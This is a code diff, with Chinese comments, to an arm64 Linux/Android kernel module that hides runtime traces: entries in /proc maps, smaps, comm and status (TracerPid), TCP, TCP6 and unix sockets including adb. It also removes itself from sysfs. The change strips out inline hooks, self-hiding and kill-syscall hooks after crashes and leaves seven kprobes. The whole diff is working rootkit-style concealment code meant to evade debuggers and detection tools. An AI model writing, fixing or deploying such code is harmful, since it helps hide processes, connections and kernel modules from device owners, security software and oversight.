@@ -571,7 +571,7 @@ static int   (*p_set_memory_x)(unsigned long, int);
 static int   (*p_set_memory_nx)(unsigned long, int);
 static int   (*p_patch_text)(void *[], u32[], int);
 
-static int my_resolve_symbols(void)
+static int __maybe_unused my_resolve_symbols(void)
 {
 	p_module_alloc   = (void *)my_lookup_name("module_alloc");
 	p_module_memfree = (void *)my_lookup_name("module_memfree");
@@ -788,7 +788,7 @@ long ih_attr_handler(const struct pt_regs *regs)
 static struct ihook ih_kill, ih_tkill, ih_tgkill, ih_attr;
 static struct ihook ih_prctl_h, ih_fill_h;
 
-static int ihook_init(void)
+static int __maybe_unused ihook_init(void)
 {
 	int ok = 0;
 
@@ -816,7 +816,7 @@ static int ihook_init(void)
  * 回 target+16）。tramp 是 module_alloc 的独立内存，模块卸载后仍然有效，
  * 所以不会出现「跳进已释放模块代码」那种必崩，最多是 hook 失效。
  */
-static int ihook_exit(void)
+static int __maybe_unused ihook_exit(void)
 {
 	struct ihook *hs[6];
 	int bad = 0, i;
@@ -910,7 +910,7 @@ static void self_post(struct kprobe *p, struct pt_regs *regs, unsigned long flag
 static struct kprobe kp_mods = { .symbol_name = "m_show", .post_handler = self_post };
 static struct kprobe kp_ksym = { .symbol_name = "s_show", .post_handler = self_post };
 
-static int self_hide_init(void)
+static int __maybe_unused self_hide_init(void)
 {
 	int a = 0, b = 0;
 
@@ -926,7 +926,7 @@ static int self_hide_init(void)
 	return (a ? 0 : 1) + (b ? 0 : 1);
 }
 
-static void self_hide_exit(void)
+static void __maybe_unused self_hide_exit(void)
 {
 	if (kp_mods.addr)
 		unregister_kprobe(&kp_mods);
@@ -1197,59 +1197,39 @@ static struct kprobe kp_tcp  = { .symbol_name = "tcp4_seq_show", .pre_handler = 
 /* 同一个 handler 复用到 smaps 与 tcp6：参数位置一致 */
 static struct kprobe kp_smap = { .symbol_name = "show_smap", .pre_handler = maps_pre, .post_handler = maps_post };
 static struct kprobe kp_tcp6 = { .symbol_name = "tcp6_seq_show", .pre_handler = tcp_pre, .post_handler = tcp_post };
-static struct kprobe kp_kill   = { .symbol_name = "__arm64_sys_kill",   .pre_handler = kill_pre,   .post_handler = kill_post };
-static struct kprobe kp_tkill  = { .symbol_name = "__arm64_sys_tkill",  .pre_handler = tkill_pre,  .post_handler = tkill_post };
-static struct kprobe kp_tgkill = { .symbol_name = "__arm64_sys_tgkill", .pre_handler = tgkill_pre, .post_handler = tgkill_post };
-static struct kprobe kp_attr   = { .symbol_name = "__arm64_sys_sched_getattr", .pre_handler = attr_pre, .post_handler = attr_post };
+static struct kprobe __maybe_unused kp_kill   = { .symbol_name = "__arm64_sys_kill",   .pre_handler = kill_pre,   .post_handler = kill_post };
+static struct kprobe __maybe_unused kp_tkill  = { .symbol_name = "__arm64_sys_tkill",  .pre_handler = tkill_pre,  .post_handler = tkill_post };
+static struct kprobe __maybe_unused kp_tgkill = { .symbol_name = "__arm64_sys_tgkill", .pre_handler = tgkill_pre, .post_handler = tgkill_post };
+static struct kprobe __maybe_unused kp_attr   = { .symbol_name = "__arm64_sys_sched_getattr", .pre_handler = attr_pre, .post_handler = attr_post };
 
 /* 照 fgetpriority：删 sysfs 前先存父节点，恢复时才放得回原位 */
 static struct kobject *mymod_parent_backup;
 
 static int __init mymod_init(void)
 {
-	int r1, r2, r3, r4, r5, r6, r7, r8, r9, r10, r11;
-	r1 = register_kprobe(&kp_maps);
-	r2 = register_kprobe(&kp_comm);
-	r3 = register_kprobe(&kp_stat);
-	r4 = register_kprobe(&kp_tcp);
-	r5 = register_kprobe(&kp_smap);
-	r6 = register_kprobe(&kp_tcp6);
-	/* 先试 inline hook：装上的就不再注册 kprobe —— /sys/kernel/debug/kprobes/list
-	 * 里看不到它，也没有单步异常的时序。装不上的才退回 kprobe。
+	int r1, r2, r3, r4, r5, r6, r11;
+
+	/*
+	 * A 版：只留 7 个 kprobe，每个符号在 kallsyms 里都唯一。
+	 * 砍掉的三样及理由：
+	 *   self_hide  —— m_show / s_show 各有 2~3 个同名符号，按名注册必失败；
+	 *                 而且 SUSFS 已经在删 /proc/modules 和 /proc/kallsyms 的行，重复。
+	 *   proc_lookup—— 要 filp_open("/proc/kallsyms")，两次崩溃最可疑的点。
+	 *   filldir64  —— 与 tango32 模块里的静态函数同名，挂错地址会崩。
 	 */
-	/* 先把不导出的内核函数地址解析出来，拿不到就整层放弃 */
-	if (my_resolve_symbols())
-		on_ihook = false;
+	r1  = register_kprobe(&kp_maps);
+	r2  = register_kprobe(&kp_comm);
+	r3  = register_kprobe(&kp_stat);
+	r4  = register_kprobe(&kp_tcp);
+	r5  = register_kprobe(&kp_smap);
+	r6  = register_kprobe(&kp_tcp6);
 	r11 = register_kprobe(&kp_unix);
-	/* 补丁函数不管开不开 ihook 都要先拿到 —— prctl / filldir64 也靠它，
-	 * 只在 ihook_init() 里找的话，on_ihook=0 时这两个永远装不上 */
-	if (!ih_patch_arr)
-		ih_patch_arr = (ih_patch_arr_fn)p_patch_text;
-	if (on_ihook)
-		ihook_init();
-	/* 访问通道 + 进程隐藏：都靠 inline hook（kprobe 拦不住"什么都不写"） */
-	if (ih_patch_arr) {
-		ih_install(&ih_prctl_h, &ih_prctl_ptr, "__arm64_sys_prctl",
-			   (void *)ih_prctl_thunk);
-		if (on_hide_proc)
-			ih_install(&ih_fill_h, &ih_filldir_ptr, "filldir64",
-				   (void *)ih_filldir_thunk);
-	}
-	r7  = ih_kill.installed   ? 0 : register_kprobe(&kp_kill);
-	r8  = ih_tkill.installed  ? 0 : register_kprobe(&kp_tkill);
-	r9  = ih_tgkill.installed ? 0 : register_kprobe(&kp_tgkill);
-	r10 = ih_attr.installed   ? 0 : register_kprobe(&kp_attr);
-	self_hide_init();
-	/* 拆成三行打：单行十个字段在某些 dmesg 缓冲里会被截断，看不出真假 */
-	pr_info(DRV ": kprobe procfs maps=%d comm=%d status=%d\n", r1, r2, r3);
-	pr_info(DRV ": kprobe net    tcp=%d tcp6=%d unix=%d\n", r4, r6, r11);
-	pr_info(DRV ": kprobe probe  smap=%d kill=%d tkill=%d tgkill=%d attr=%d\n",
-		r5, r7, r8, r9, r10);
-	pr_info(DRV ": on_ihook=%d uid_min=%u\n", on_ihook, uid_min);
-	/* 全失败才算失败；部分成功就部分生效，不连坐 */
+
+	pr_info(DRV ": kprobe maps=%d comm=%d status=%d smap=%d tcp=%d tcp6=%d unix=%d (uid>=%u)\n",
+		r1, r2, r3, r5, r4, r6, r11, uid_min);
 	if (r11)
 		pr_warn(DRV ": unix_seq_show unavailable (%d), adb socket not hidden\n", r11);
-	if (r1 && r2 && r3 && r4 && r5 && r6 && r7 && r8 && r9 && r10)
+	if (r1 && r2 && r3 && r4 && r5 && r6)
 		return -EINVAL;
 
 	/* 从 sysfs 摘掉 /sys/module/mymod（与 fgetpriority 同做法） */
@@ -1263,14 +1243,7 @@ static void __exit mymod_exit(void)
 	/* 卸载前放回原位（用备份的父节点，不是 kernel_kobj） */
 	if (kobject_add(&THIS_MODULE->mkobj.kobj, mymod_parent_backup, "%s", THIS_MODULE->name))
 		pr_err(DRV ": kobject_add failed on exit (sysfs entry not restored)\n");
-	self_hide_exit();
 	unregister_kprobe(&kp_unix);
-	if (ihook_exit())
-		pr_err(DRV ": some ihooks left patched\n");
-	unregister_kprobe(&kp_attr);
-	unregister_kprobe(&kp_tgkill);
-	unregister_kprobe(&kp_tkill);
-	unregister_kprobe(&kp_kill);
 	unregister_kprobe(&kp_tcp6);
 	unregister_kprobe(&kp_smap);
 	unregister_kprobe(&kp_tcp);
@@ -1289,4 +1262,4 @@ MODULE_LICENSE("GPL");
 
 MODULE_AUTHOR("local");
 MODULE_DESCRIPTION("runtime hide: maps/smaps/comm/TracerPid/tcp/tcp6/liveness");
-MODULE_VERSION("0.7");
+MODULE_VERSION("0.8");
